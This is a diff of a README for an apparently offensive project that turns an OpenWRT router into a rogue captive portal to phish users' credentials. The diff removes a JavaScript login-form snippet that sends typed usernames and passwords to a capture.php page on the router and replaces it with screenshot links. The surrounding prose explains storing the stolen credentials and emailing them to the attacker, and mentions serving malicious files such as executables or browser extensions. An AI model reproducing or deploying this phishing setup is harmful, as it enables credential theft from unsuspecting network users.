@@ -57,22 +57,17 @@ In `/etc/config/uhttpd`, add the interpreter of the line `list interpreter '.php
 ### B - Set up the welcome page and capture the credentials
 We want to create a specific presentation page for our target environment in an attempt to trick users into sending their credentials. We could also try to run malicious JavaScript or serve a malicious file such as an executable file, a browser extension or PDF.
 
-To capture the credentials sent, I use the following code for the login form (snippet):
-```console
-<script type="text/javascript">
- function submitTextToCapture() {
-      username = document.getElementById("username").value;
-      password = document.getElementById("password").value;
-      window.location = "http://192.168.0.1/capture.php?username=" + username + "&password=" + password;
-    }
-</script>
-<form class="login-form">
- <input type="text" id="username" placeholder="username"/>
- <input type="password" id ="password" placeholder="password"/>
- <button type="button" id="button" onclick="submitTextToCapture()">Continue</button>
-</form>
+To capture the credentials sent, I use the following codes for the login form (snippet):
 
-```
+![Main portal](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/cap1.png)
+
+![Gmail redirection](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/cap-gmail1.png)
+
+![Password caption php](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/cap-php.png)
+
+
+
+
 This presentation page is served from the NoDogSplash server (/etc/nodegsplash/htdocs/) using port 2050. After a user enters their credentials and sends them, window.location redirects the user to capture.php that is served from the default value of OpenWRT uHTTPd server (/www/) on port 80. Sending credentials to our capture.php page now gives us the ability to use PHP to perform the actions we want. As an example, I want to store the credentials in the router and send me an email to notify me once the credentials have been captured.
 
 ### C - To write to a local file I use the PHP fwrite function:
